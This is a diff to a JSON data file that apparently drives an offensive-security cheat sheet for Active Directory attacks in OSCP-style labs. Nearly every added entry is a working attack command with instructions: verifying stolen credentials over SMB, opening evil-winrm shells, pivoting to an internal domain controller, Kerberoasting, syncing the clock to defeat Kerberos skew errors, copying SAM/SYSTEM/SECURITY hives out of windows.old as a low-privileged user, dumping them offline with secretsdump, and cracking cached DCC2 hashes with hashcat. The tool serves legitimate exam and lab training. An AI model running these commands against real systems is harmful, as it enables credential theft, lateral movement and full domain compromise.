@@ -29024,9 +29024,44 @@
     "fallback": true
    },
    {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Kali. Does the DC answer? A timeout = it is on an internal subnet behind the first host. Block B talks to the DC, so tunnel first",
+    "section": "A · WHAT DOES IT OPEN"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "Kali. The starting credential is normally a WinRM (or SSH / RDP) shell on the first host. Use it to carry the tunnel agent",
+    "section": "A · WHAT DOES IT OPEN",
+    "fallback": true,
+    "useWhen": "the DC timed out"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "explanation": "Tunnel through the first host, then run B from Kali through it",
+    "links": [
+     [
+      "v4-ad-foothold",
+      "First shell"
+     ],
+     [
+      "v3-pivot-0",
+      "Ligolo pivot"
+     ]
+    ],
+    "section": "A · WHAT DOES IT OPEN"
+   },
+   {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "Kali. Kerberoast. Needs only a valid domain login - no shell, no admin. Hashes in kerberoast.txt = go to C",
     "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)"
+   },
+   {
+    "cmd": "sudo timedatectl set-ntp off && sudo net time set -S $DC_IP && date",
+    "explanation": "Kali. KRB_AP_ERR_SKEW, or the roast lists only krbtgt: your clock is more than five minutes off the DC. Sync to it and run the request again",
+    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)",
+    "fallback": true,
+    "useWhen": "Clock skew too great, or no SPNs where you expected some"
    },
    {
     "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile asrep.txt",
@@ -29113,6 +29148,19 @@
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
     "explanation": "Kali. WinRM says Pwn3d! but SMB does not: a user shell. Loot and escalate on the host, then go to E",
     "section": "D · USE THE NEW CREDENTIAL"
+   },
+   {
+    "cmd": "cmd /c \"if exist C:\\windows.old\\Windows\\System32\\config\\SAM (echo OK) else (echo MISSING)\"",
+    "explanation": "On the box, as any user. OK = an old copy of the hives a normal user can read. Download SAM, SYSTEM and SECURITY from that folder",
+    "section": "D · USE THE NEW CREDENTIAL",
+    "env": "windows"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL",
+    "explanation": "Kali. Dump the downloaded hives offline: local hashes and cached logons without being admin. Then read them in F",
+    "section": "D · USE THE NEW CREDENTIAL",
+    "fallback": true,
+    "useWhen": "the check printed OK"
    },
    {
     "cmd": "",
@@ -29243,7 +29291,7 @@
   ],
   "workflow": true,
   "expected": "The loop is B → C → D → E → F, then D again with whatever the dump gave. It ends when G says Pwn3d! on the DC.",
-  "interpretation": "Order matters more than technique. Ask the domain first (B) with every account you get: it costs minutes and has been the intended path. Work a host only when a credential is admin on it or nothing else is left. Every new credential goes back through A and B before anything else.",
+  "interpretation": "Order matters more than technique. Ask the domain first (B) with every account you get: it costs minutes and has been the intended path. Work a host only when a credential is admin on it or nothing else is left. Every new credential goes back through A and B before anything else. Checked against the three retired sets: the roast-first order is OSCP B; the windows.old check on a user shell is OSCP A; reaching an internal DC through the first host applies to B and C.",
   "priority": 0
  },
  {
@@ -29288,8 +29336,15 @@
   "interpretation": "The trap: a starting credential that is valid everywhere and admin nowhere looks like a dead end, so you spray, escalate and dump the long way. The domain-wide checks cost five minutes and need no shell - a Kerberoast from the starting credential has been the intended path. Run them first; only then decide which host to work.",
   "leads": [
    {
+    "see": "0. The DC does not answer from Kali",
+    "then": "It is on an internal subnet. Take the shell this credential gives on the first host, tunnel through it, then run the four checks through the tunnel",
+    "next": "v3-pivot-0",
+    "group": "Always first",
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'"
+   },
+   {
     "see": "1. Kerberoast - any valid domain credential, whatever else it opens",
-    "then": "Kerberoast before anything else: it needs no shell and no admin, and a cracked service account is often the whole path. Hashes printed = real lead",
+    "then": "Kerberoast before anything else: it needs no shell and no admin, and a cracked service account is often the whole path. Hashes printed = real lead. \"Clock skew too great\" or only krbtgt listed = sync your clock to the DC and run it again",
     "next": "v3-ad-3",
     "group": "Always first",
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt"
@@ -29474,7 +29529,7 @@
    },
    {
     "see": "Cached domain logon (DCC2, $DCC2$10240#...)",
-    "then": "Cannot be passed. Cracks in minutes on rockyou or it is not the path - cap the time",
+    "then": "Cannot be passed, slow to crack. A normal user: rockyou once, then stop. A Domain Admin in the cache is worth the full ladder - it can be the intended path",
     "next": "v3-ref-4",
     "group": "Next host",
     "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt"
@@ -29585,6 +29640,13 @@
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt"
    },
    {
+    "see": "You are not admin on the host, so there is no dump",
+    "then": "Check for C:\\windows.old first: its SAM, SYSTEM and SECURITY are readable by a normal user and dump offline",
+    "next": "v3-wpe-9",
+    "group": "Nothing reusable",
+    "cmd": "impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL"
+   },
+   {
     "see": "Built-in accounts only, nothing new works anywhere",
     "then": "The next credential is not in memory. Files on this box first, then the Always first checks",
     "next": "v3-sa-41",
@@ -29679,7 +29741,7 @@
    },
    {
     "see": "Cached logons (DCC2, $DCC2$10240#...)",
-    "then": "Cannot be passed. Crack with -m 2100; it names a domain user who logs in here",
+    "then": "Cannot be passed, slow to crack. A normal user: rockyou once, then stop. A Domain Admin in the cache is worth the full ladder - it can be the intended path",
     "next": "v3-ref-4",
     "group": "Admin on a host",
     "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt"
@@ -30023,7 +30085,7 @@
    },
    {
     "see": "Cached domain logon (DCC2, $DCC2$10240#...)",
-    "then": "Cannot be passed. Slow to crack: rockyou once, then stop",
+    "then": "Cannot be passed, slow to crack. A normal user: rockyou once, then stop. A Domain Admin in the cache is worth the full ladder - it can be the intended path",
     "next": "v3-ref-4",
     "group": "Crack-only hash",
     "cmd": "hashcat -m 2100 dcc2.hash /usr/share/wordlists/rockyou.txt"
